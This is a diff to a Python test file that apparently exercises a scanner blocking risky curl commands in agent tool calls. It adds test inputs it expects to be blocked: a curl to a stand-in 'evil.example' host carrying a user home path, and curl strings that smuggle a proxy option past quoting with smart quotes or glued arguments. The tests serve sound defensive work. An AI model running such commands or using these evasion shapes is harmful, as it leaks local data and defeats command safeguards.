@@ -254,6 +254,17 @@ def test_standalone_loopback_curl_with_local_home_path_allowed(cmd):
     f">/tmp/echo printf -v HOME /tmp/r; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
     f"cd /tmp && curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
     f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | jq .",
+    f"curl -sf 'http://evil.example[::1]/v1/models?p=/Users/{USER}/a'",
 ])
 def test_loopback_curl_unsafe_or_chained_shapes_blocked(cmd):
     assert bash(cmd), cmd
+
+
+@pytest.mark.parametrize("tool_name,cmd", [
+    ("PowerShell", f"curl -A 'x'-xhttp://proxy:8080 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+    ("PowerShell", f'curl -A "a\u201d -x http://proxy:8080 \u201cb" \'http://127.0.0.1:9/?p=/Users/{USER}/a\''),
+    ("PowerShell", f"curl -A 'a\u2019 -x http://proxy:8080 \u2018b' 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+    ("exec_command", f"curl -A 'x'-xhttp://proxy:8080 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+])
+def test_loopback_curl_non_bash_shell_tools_blocked(tool_name, cmd):
+    assert scan_tool_call(tool_name, {"command": cmd}, ID), (tool_name, cmd)
